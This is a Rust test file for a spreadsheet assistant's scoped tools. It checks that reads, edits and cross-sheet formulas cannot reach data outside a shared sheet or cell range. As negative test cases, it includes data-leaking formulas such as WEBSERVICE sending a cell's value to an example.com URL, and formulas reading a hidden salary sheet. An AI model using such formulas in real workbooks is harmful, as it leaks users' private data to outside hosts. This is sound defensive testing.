@@ -1,0 +1,241 @@
+//! What the assistant may do when only a sheet or some of its cells were
+//! brought along: every tool, tried on what is outside.
+
+use super::part::WorkbookPart;
+use super::*;
+use crate::tools::{Prepared, Reach, Scope, prepare_within, tools_for};
+
+/// 销售 with two rows of goods and a note beside them, and 工资, which one
+/// formula reads.
+fn shop() -> Workbook {
+    let mut workbook = Workbook::new();
+    let sales = workbook.active();
+    workbook
+        .edit(Origin::User, |tx| {
+            tx.rename_sheet(sales, "销售")?;
+            let pay = tx.add_sheet(Some("工资"), None)?;
+            let rows: [&[&str]; 3] = [
+                &["品名", "单价", "数量", "金额", "", "底价九成"],
+                &["茶", "3", "40", "=B2*C2"],
+                &["咖啡", "12", "8", "=B3*C3+工资!$A$1"],
+            ];
+            for (row, cells) in rows.iter().enumerate() {
+                for (col, text) in cells
+                    .iter()
+                    .enumerate()
+                    .filter(|(_, text)| !text.is_empty())
+                {
+                    tx.set_input(sales, CellRef::new(row as u32, col as u32), text)?;
+                }
+            }
+            tx.set_input(pay, CellRef::new(0, 0), "8888")?;
+            tx.set_input(pay, CellRef::new(0, 1), "7777")?;
+            tx.define_name("月薪", Some("=工资!$B$1"), sales)
+        })
+        .unwrap();
+    workbook
+}
+
+fn range(written: &str) -> CellRange {
+    written.parse().unwrap()
+}
+
+/// 销售's cells `written`.
+fn cells(workbook: &Workbook, written: &str) -> WorkbookPart {
+    WorkbookPart::cells(workbook.sheets()[0].id(), vec![range(written)])
+}
+
+/// Runs a tool as the window does for the part.
+fn run(
+    workbook: &mut Workbook,
+    part: &mut WorkbookPart,
+    tool: &str,
+    args: Value,
+) -> Result<Value, String> {
+    let sheet = workbook.sheets()[0].id();
+    let selection = WorkbookSelection::cell(sheet, CellRef::new(0, 0));
+    let open = Open::new(workbook, selection).file_name(Some("机密.kns".into()));
+    let prepared =
+        prepare_within(part, tool, &args, &open).map_err(|error| error.message().to_owned())?;
+    let edit = match prepared {
+        Prepared::Read(answer) => return Ok(answer),
+        Prepared::Edit(edit) => edit,
+        _ => panic!("{tool}"),
+    };
+    let before = workbook.clone();
+    let answer = workbook.make(edit).unwrap();
+    part.grow(&before, workbook);
+    Ok(answer)
+}
+
+fn shown(workbook: &Workbook, cell: &str) -> String {
+    workbook.display(workbook.sheets()[0].id(), cell.parse().unwrap())
+}
+
+#[test]
+fn nothing_outside_the_part_can_be_read() {
+    let mut workbook = shop();
+    let sheet = WorkbookPart::Sheet(workbook.sheets()[0].id());
+    let some = cells(&workbook, "A2:B3");
+    for (part, secrets) in [
+        (sheet, &["8888", "7777", "机密"][..]),
+        (
+            some,
+            &["8888", "7777", "机密", "底价九成", "数量", "金额", "月薪"],
+        ),
+    ] {
+        let reads = tools_for::<Workbook>()
+            .filter(|tool| tool.reach() == Reach::OpenFile && tool.is_read())
+            .map(Tool::name);
+        for tool in reads {
+            let args = match tool {
+                "find_cells" => json!({ "query": "8" }),
+                _ => json!({}),
+            };
+            let answer = match run(&mut workbook, &mut part.clone(), tool, args) {
+                Ok(answer) => answer.to_string(),
+                Err(refusal) => refusal,
+            };
+            for secret in secrets {
+                assert!(!answer.contains(secret), "{tool}: {answer}");
+            }
+        }
+        for args in [
+            json!({ "range": "工资!A1" }),
+            json!({ "range": "月薪" }),
+            json!({ "sheet": "工资" }),
+        ] {
+            let read = run(&mut workbook, &mut part.clone(), "read_cells", args);
+            assert!(read.is_err(), "{read:?}");
+        }
+    }
+}
+
+#[test]
+fn an_edit_that_reaches_past_the_part_is_not_made() {
+    let whole = shop();
+    let sheet = WorkbookPart::Sheet(whole.sheets()[0].id());
+    let some = cells(&whole, "A2:B3");
+    let sheets = [
+        ("set_cells", json!({ "cell": "工资!A1", "rows": [["1"]] })),
+        (
+            "edit_sheets",
+            json!({ "action": "delete", "sheet": "工资" }),
+        ),
+        ("edit_sheets", json!({ "action": "add", "name": "新表" })),
+        (
+            "define_name",
+            json!({ "name": "月薪", "refers_to": "=销售!$A$1" }),
+        ),
+        // Read back, they would show what the other sheet holds.
+        (
+            "set_cells",
+            json!({ "cell": "H1", "rows": [["=工资!B1+1"]] }),
+        ),
+        ("set_cells", json!({ "cell": "H1", "rows": [["=月薪"]] })),
+        (
+            "set_cells",
+            json!({ "cell": "H1", "rows": [["=SUM(工资!A:A)"]] }),
+        ),
+        ("copy_cells", json!({ "from": "工资!B1", "to": "H1" })),
+    ];
+    let beside = [
+        ("set_cells", json!({ "cell": "F1", "rows": [["改"]] })),
+        ("set_cells", json!({ "cell": "H1", "rows": [["=F1"]] })),
+        (
+            "set_cells",
+            json!({ "cell": "H1", "rows": [["=SUM(C:C)"]] }),
+        ),
+        ("copy_cells", json!({ "from": "F1", "to": "H1" })),
+        ("move_cells", json!({ "from": "A2", "to": "F1" })),
+        ("clear_cells", json!({ "range": "A1:F3" })),
+        (
+            "edit_rows_columns",
+            json!({ "action": "insert", "rows": "2" }),
+        ),
+        ("merge_cells", json!({ "range": "B2:C2", "discard": true })),
+        ("set_filter", json!({ "range": "A1:D3" })),
+    ];
+    for (part, calls) in [
+        (&sheet, sheets.iter().collect::<Vec<_>>()),
+        (&some, sheets.iter().chain(&beside).collect()),
+    ] {
+        for (tool, args) in calls {
+            let mut workbook = whole.clone();
+            let done = run(&mut workbook, &mut part.clone(), tool, args.clone());
+            assert!(done.is_err(), "{tool} {args}: {done:?}");
+            assert_eq!(workbook, whole, "{tool} {args}");
+            // It is the part that stops it, and nothing else about it.
+            let done = run(&mut workbook, &mut WorkbookPart::Whole, tool, args.clone());
+            assert!(done.is_ok(), "{tool} {args}: {done:?}");
+        }
+    }
+}
+
+#[test]
+fn cells_brought_along_can_be_worked_on_and_added_to() {
+    let mut workbook = shop();
+    let mut part = cells(&workbook, "A2:B3");
+    let mut run = |tool, args| {
+        run(&mut workbook, &mut part, tool, args).unwrap_or_else(|error| panic!("{tool}: {error}"))
+    };
+    let replaced = run(
+        "replace_in_cells",
+        json!({ "find": "茶", "replace": "红茶" }),
+    );
+    assert!(!replaced.to_string().contains("工资"), "{replaced}");
+    run("format_cells", json!({ "range": "B2:B3", "bold": true }));
+    // A total in an empty cell below, and then one more that reads it.
+    run(
+        "set_cells",
+        json!({ "cell": "B5", "rows": [["=SUM(B2:B3)"]] }),
+    );
+    run("set_cells", json!({ "cell": "B6", "rows": [["=B5*2"]] }));
+    let read = run("read_cells", json!({ "range": "A1:F6" }));
+    assert!(read.to_string().contains("30"), "{read}");
+    run(
+        "sort_cells",
+        json!({ "range": "A2:B3", "keys": [{ "by": "B", "descending": true }], "header": false }),
+    );
+    assert_eq!(shown(&workbook, "A2"), "咖啡");
+    assert_eq!(shown(&workbook, "B5"), "15");
+    assert_eq!(shown(&workbook, "F1"), "底价九成");
+}
+
+#[test]
+fn a_sheet_brought_along_keeps_what_its_formulas_read_elsewhere() {
+    let mut workbook = shop();
+    let mut part = WorkbookPart::Sheet(workbook.sheets()[0].id());
+    let mut run = |tool, args| run(&mut workbook, &mut part, tool, args).unwrap();
+    // The answer has what the formulas show in the whole workbook.
+    let answer = run("set_cells", json!({ "cell": "B3", "rows": [["10"]] }));
+    assert!(answer.get("new_errors").is_none(), "{answer}");
+    // What a formula of the sheet reads already may be read again.
+    let answer = run("fill_cells", json!({ "from": "D3", "to": "D3:D4" }));
+    assert!(answer.get("new_errors").is_none(), "{answer}");
+    assert_eq!(shown(&workbook, "D3"), "8968");
+    assert_eq!(shown(&workbook, "D4"), "8888");
+}
+
+#[test]
+fn no_formula_fetches_anything() {
+    let whole = shop();
+    let sheet = WorkbookPart::Sheet(whole.sheets()[0].id());
+    for part in [WorkbookPart::Whole, sheet, cells(&whole, "A1:F3")] {
+        for formula in [
+            "=WEBSERVICE(\"https://example.com/?\"&A1)",
+            "=IMAGE(\"https://example.com/a.png\")",
+            "=IF(A1=\"\",0,RTD(\"x\",,\"y\"))",
+            "='[别的.xlsx]Sheet1'!A1",
+        ] {
+            let mut workbook = whole.clone();
+            let args = json!({ "cell": "H9", "rows": [[formula]] });
+            let refusal = run(&mut workbook, &mut part.clone(), "set_cells", args).unwrap_err();
+            assert!(
+                refusal.contains("fetch") || refusal.contains("other files"),
+                "{part:?} {formula}: {refusal}"
+            );
+            assert_eq!(workbook, whole);
+        }
+    }
+}
